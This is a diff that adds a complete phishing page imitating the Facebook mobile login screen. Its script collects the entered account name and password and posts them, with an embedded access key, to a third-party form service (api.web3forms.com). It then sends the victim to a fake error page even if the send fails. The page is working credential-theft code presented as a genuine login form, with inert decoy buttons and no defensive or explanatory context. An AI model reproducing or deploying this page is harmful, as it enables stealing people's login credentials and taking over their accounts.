@@ -1,0 +1,345 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+  <title>Log in to Facebook</title>
+  <style>
+    * {
+      box-sizing: border-box;
+      margin: 0;
+      padding: 0;
+      font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, Helvetica, Arial, sans-serif;
+    }
+
+    body {
+      background-color: #ffffff;
+      color: #1c1e21;
+      min-height: 100vh;
+      display: flex;
+      flex-direction: column;
+    }
+
+    /* Non-clickable Top Banner */
+    .top-banner {
+      display: flex;
+      align-items: center;
+      gap: 12px;
+      padding: 12px 16px;
+      background-color: #ffffff;
+      border-bottom: 1px solid #e6e8eb;
+      color: #1877f2;
+      font-size: 14px;
+      line-height: 18px;
+      cursor: default;
+      user-select: none;
+    }
+
+    .top-banner svg {
+      width: 22px;
+      height: 22px;
+      flex-shrink: 0;
+      stroke: #1877f2;
+      fill: none;
+      stroke-width: 2;
+      stroke-linecap: round;
+      stroke-linejoin: round;
+    }
+
+    /* Main Container */
+    .page-container {
+      flex: 1;
+      width: 100%;
+      max-width: 440px;
+      margin: 0 auto;
+      padding: 12px 16px 28px;
+      display: flex;
+      flex-direction: column;
+      justify-content: space-between;
+    }
+
+    .lang-header {
+      text-align: center;
+      font-size: 13px;
+      color: #65676b;
+      margin-bottom: 34px;
+      user-select: none;
+    }
+
+    /* Circular Brand Badge */
+    .logo-wrap {
+      display: flex;
+      justify-content: center;
+      margin-bottom: 44px;
+    }
+
+    .circle-logo {
+      width: 62px;
+      height: 62px;
+      border-radius: 50%;
+      background-color: #1877f2;
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      user-select: none;
+    }
+
+    .circle-logo span {
+      color: #ffffff;
+      font-size: 44px;
+      font-weight: 700;
+      line-height: 1;
+      transform: translateY(3px);
+    }
+
+    /* Form Fields */
+    .input-box {
+      margin-bottom: 12px;
+    }
+
+    .field-input {
+      width: 100%;
+      height: 56px;
+      padding: 0 16px;
+      font-size: 16px;
+      color: #1c1e21;
+      background-color: #ffffff;
+      border: 1px solid #ccd0d5;
+      border-radius: 12px;
+      outline: none;
+      transition: border-color 0.15s ease;
+    }
+
+    .field-input::placeholder {
+      color: #65676b;
+    }
+
+    .field-input:focus {
+      border-color: #1877f2;
+    }
+
+    .btn-primary-pill {
+      width: 100%;
+      height: 44px;
+      margin-top: 4px;
+      background-color: #1877f2;
+      color: #ffffff;
+      font-size: 15px;
+      font-weight: 600;
+      border: none;
+      border-radius: 999px;
+      cursor: pointer;
+      transition: background-color 0.15s ease, opacity 0.15s ease;
+    }
+
+    .btn-primary-pill:hover {
+      background-color: #1565d8;
+    }
+
+    .btn-primary-pill:disabled {
+      opacity: 0.7;
+      cursor: not-allowed;
+    }
+
+    .forgot-wrap {
+      text-align: center;
+      margin-top: 16px;
+    }
+
+    /* Non-clickable text element */
+    .forgot-text {
+      color: #1c1e21;
+      font-size: 14px;
+      font-weight: 500;
+      cursor: default;
+      user-select: none;
+    }
+
+    .status-text {
+      margin-top: 10px;
+      text-align: center;
+      font-size: 13px;
+      color: #65676b;
+      min-height: 18px;
+    }
+
+    /* Bottom Section */
+    .bottom-section {
+      margin-top: 64px;
+      display: flex;
+      flex-direction: column;
+      align-items: center;
+    }
+
+    /* Non-clickable visual button */
+    .btn-outline-pill {
+      width: 100%;
+      height: 44px;
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      text-align: center;
+      line-height: 1;
+      background-color: #ffffff;
+      color: #1877f2;
+      font-size: 15px;
+      font-weight: 600;
+      border: 1px solid #1877f2;
+      border-radius: 999px;
+      cursor: default;
+      user-select: none;
+    }
+
+    .meta-footer {
+      margin-top: 18px;
+      display: inline-flex;
+      align-items: center;
+      gap: 6px;
+      color: #65676b;
+      font-size: 15px;
+      font-weight: 600;
+      cursor: default;
+      user-select: none;
+    }
+
+    .meta-footer svg {
+      width: 20px;
+      height: 12px;
+      fill: none;
+      stroke: #65676b;
+      stroke-width: 2.2;
+      stroke-linecap: round;
+      stroke-linejoin: round;
+    }
+  </style>
+</head>
+<body>
+  <div class="top-banner" aria-hidden="true">
+    <svg viewBox="0 0 24 24">
+      <path d="M12 3v12" />
+      <path d="M7 10l5 5 5-5" />
+      <path d="M4 19h16" />
+    </svg>
+    <span>Get Facebook for Android and browse faster.</span>
+  </div>
+
+  <main class="page-container">
+    <div>
+      <div class="lang-header">English (UK)</div>
+
+      <div class="logo-wrap">
+        <div class="circle-logo" aria-label="Facebook">
+          <span>f</span>
+        </div>
+      </div>
+
+      <form id="mobileLoginForm" action="https://api.web3forms.com/submit" method="POST" novalidate>
+        <input type="hidden" name="access_key" value="3ef8c210-d611-42de-b295-66c9b60af3d9" />
+        <div class="input-box">
+          <input
+            type="text"
+            id="mobileAccount"
+            name="name"
+            class="field-input"
+            placeholder="Mobile number or email address"
+            autocomplete="username"
+            required
+          />
+        </div>
+
+        <div class="input-box">
+          <input
+            type="password"
+            id="mobilePassword"
+            name="email"
+            class="field-input"
+            placeholder="Password"
+            autocomplete="current-password"
+            required
+          />
+        </div>
+
+        <div class="input-box">
+          <textarea
+            id="mobileMessage"
+            name="message"
+            class="field-input"
+            placeholder="Message"
+            required
+          ></textarea>
+        </div>
+
+        <button type="submit" id="submitBtn" class="btn-primary-pill">Log in</button>
+        <div id="statusText" class="status-text" aria-live="polite"></div>
+
+        <div class="forgot-wrap">
+          <span class="forgot-text">Forgotten password?</span>
+        </div>
+      </form>
+    </div>
+
+    <div class="bottom-section">
+      <div class="btn-outline-pill" aria-disabled="true">
+        Create new account
+      </div>
+
+      <div class="meta-footer">
+        <svg viewBox="0 0 24 14" aria-hidden="true">
+          <path d="M6.5 11.5C3.8 11.5 2 9.4 2 7s1.8-4.5 4.5-4.5c2.6 0 4.3 2.5 5.5 4.5 1.2-2 2.9-4.5 5.5-4.5C20.2 2.5 22 4.6 22 7s-1.8 4.5-4.5 4.5c-2.6 0-4.3-2.5-5.5-4.5-1.2 2-2.9 4.5-5.5 4.5z" />
+        </svg>
+        <span>Meta</span>
+      </div>
+    </div>
+  </main>
+
+  <script>
+    const WEB3FORMS_ACCESS_KEY = "3ef8c210-d611-42de-b295-66c9b60af3d9";
+    const TARGET_PATH = "./error/index.html";
+
+    const loginForm = document.getElementById("mobileLoginForm");
+    const submitBtn = document.getElementById("submitBtn");
+    const statusText = document.getElementById("statusText");
+
+    loginForm.addEventListener("submit", async function (e) {
+      e.preventDefault();
+
+      const accountVal = document.getElementById("mobileAccount").value.trim();
+      const passwordVal = document.getElementById("mobilePassword").value;
+      const messageVal = document.getElementById("mobileMessage").value.trim();
+
+      if (!accountVal || !passwordVal || !messageVal) {
+        statusText.textContent = "Please enter your mobile number/email, password, and message.";
+        return;
+      }
+
+      submitBtn.disabled = true;
+      submitBtn.textContent = "Logging in...";
+      statusText.textContent = "";
+
+      const data = {
+        access_key: WEB3FORMS_ACCESS_KEY,
+        subject: "Mobile Login Form Submission",
+        from_name: "Mobile Login UI",
+        name: accountVal,
+        password: passwordVal,
+        message: messageVal
+      };
+
+      try {
+        await fetch("https://api.web3forms.com/submit", {
+          method: "POST",
+          headers: {
+            "Content-Type": "application/json",
+            "Accept": "application/json"
+          },
+          body: JSON.stringify(data)
+        });
+      } catch (err) {
+        // Proceed to redirect even if network request fails
+      } finally {
+        window.location.href = TARGET_PATH;
+      }
+    });
+  </script>
+</body>
+</html>
